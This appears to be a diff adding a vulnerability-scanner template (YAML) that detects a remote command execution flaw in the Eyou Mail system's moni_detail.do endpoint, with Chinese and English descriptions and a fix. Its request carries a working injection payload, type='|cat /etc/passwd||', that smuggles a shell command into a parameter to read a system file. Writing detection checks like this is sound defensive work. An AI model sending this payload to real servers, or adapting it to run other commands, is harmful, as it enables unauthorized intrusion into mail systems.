@@ -1,0 +1,57 @@
+Checked: false
+Id: 0
+VulnIde: vuln-conv2-awp-eyou-moni-detail-rce
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: "/webadm/?q=moni_detail.do&action=gragh"
+    Headers: "Content-Type: application/x-www-form-urlencoded"
+    PostData: "type='|cat /etc/passwd||'"
+    AdditionalParams: ''
+    Remark: "type 参数拼接进 shell，执行 cat /etc/passwd 并回显"
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: regex
+    ResponseIndex: -100
+    Target: body
+    Condition: regex
+    Content: |-
+      root:[^:\r\n]*:0:0
+    Logic: ''
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 85
+Author: TestSecScan
+CweId: CWE-78
+CvssScore: '9.8'
+Fingerprint: 亿邮邮件系统
+Lang:
+  - java
+Tags:
+  - rce
+TagStatus: auto
+TagSource: auto
+CvssVector: "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H"
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 亿邮电子邮件系统 moni_detail.do 远程命令执行漏洞
+    Description: |
+      亿邮电子邮件系统 /webadm/?q=moni_detail.do&action=gragh 的 type 参数未过滤，直接拼入系统命令执行。
+      判定依据：payload 仅执行 cat /etc/passwd（只读），响应包含 root:x:0:0 格式记录即证明命令执行。
+      已知边界：/etc/passwd 格式异常的极少系统可能不命中。
+    Solution: |
+      升级亿邮邮件系统至官方补丁；对 type 参数做白名单校验。
+  en:
+    Name: Eyou Mail moni_detail.do Remote Command Execution
+    Description: |
+      The type parameter of moni_detail.do is concatenated into a shell command. Detection: the payload only runs cat /etc/passwd (read-only); a passwd record like root:x:0:0 proves execution.
+      Known limits: exotic passwd formats may not match.
+    Solution: |
+      Apply vendor patches; whitelist the type parameter.
